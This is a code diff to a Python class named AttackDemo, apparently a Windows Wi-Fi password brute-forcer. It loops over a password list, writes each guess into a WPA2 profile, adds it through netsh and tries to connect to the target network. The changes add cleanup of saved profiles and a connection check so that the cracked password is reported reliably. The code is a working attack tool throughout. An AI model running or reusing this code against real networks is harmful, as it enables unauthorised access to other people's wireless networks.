@@ -404,6 +404,21 @@ class AttackDemo:
         log(f"  Creating WiFi profiles and attempting connections...")
         log(f"  Each attempt: create XML profile -> add to Windows -> connect -> cleanup\n")
 
+        # Step 0: Disconnect and remove saved profiles to avoid false positives
+        log(f"  Preparing: removing saved profiles for '{ssid}' to avoid false positives...")
+        try:
+            subprocess.run(['netsh', 'wlan', 'disconnect'], capture_output=True, timeout=8)
+            profiles_result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'],
+                                           capture_output=True, text=True, timeout=8)
+            for line in profiles_result.stdout.split('\n'):
+                if ssid.lower() in line.lower() and 'All User Profile' in line:
+                    m = re.search(r':\s*(.+)$', line)
+                    if m:
+                        subprocess.run(['netsh', 'wlan', 'delete', 'profile', f'name={m.group(1).strip()}'],
+                                     capture_output=True, timeout=8)
+            time.sleep(0.5)
+        except: pass
+
         found = None
         tried = 0
         start_time = time.time()
@@ -415,7 +430,7 @@ class AttackDemo:
                 rate = tried / elapsed if elapsed > 0 else 0
                 log(f"  [{tried:,}/{len(passwords):,}] Testing: '{pw}' ... ({rate:.0f} pw/sec)")
             try:
-                xml = f"""<?xml version="1.0"?><WLANProfile xmlns="http://www.microsoft.com/networking/WLAN/profile/v1"><name>{ssid}</name><SSIDConfig><SSID><name>{ssid}</name></SSID></SSIDConfig><connectionType>ESS</connectionType><connectionMode>auto</connectionMode><MSM><security><authEncryption><authentication>WPA2PSK</authentication><encryption>AES</encryption><useOneX>false</useOneX></authEncryption><sharedKey><keyType>passPhrase</keyType><protected>false</protected><keyMaterial>{pw}</keyMaterial></sharedKey></security></MSM></WLANProfile>"""
+                xml = f"""<?xml version="1.0"?><WLANProfile xmlns="http://www.microsoft.com/networking/WLAN/profile/v1"><name>{ssid}</name><SSIDConfig><SSID><name>{ssid}</name></SSID></SSIDConfig><connectionType>ESS</connectionType><connectionMode>manual</connectionMode><MSM><security><authEncryption><authentication>WPA2PSK</authentication><encryption>AES</encryption><useOneX>false</useOneX></authEncryption><sharedKey><keyType>passPhrase</keyType><protected>false</protected><keyMaterial>{pw}</keyMaterial></sharedKey></security></MSM></WLANProfile>"""
                 pf = os.path.join(os.environ.get('TEMP', 'C:\\Windows\\Temp'), f'_nsa_demo_{ssid[:8]}.xml')
                 with open(pf, 'w') as f: f.write(xml)
                 subprocess.run(['netsh', 'wlan', 'add', 'profile', f'filename={pf}'], capture_output=True, timeout=10)
@@ -423,7 +438,13 @@ class AttackDemo:
                 subprocess.run(['netsh', 'wlan', 'delete', 'profile', f'name={ssid}'], capture_output=True, timeout=8)
                 try: os.remove(pf)
                 except: pass
-                if 'success' in r.stdout.lower(): found = pw; break
+                if 'success' in r.stdout.lower():
+                    # VERIFY connection before accepting
+                    time.sleep(1)
+                    check = subprocess.run(['netsh', 'wlan', 'show', 'interfaces'],
+                                         capture_output=True, text=True, timeout=8)
+                    if ssid.lower() in check.stdout.lower() and 'connected' in check.stdout.lower():
+                        found = pw; break
             except:
                 try: subprocess.run(['netsh', 'wlan', 'delete', 'profile', f'name={ssid}'], capture_output=True, timeout=8)
                 except: pass
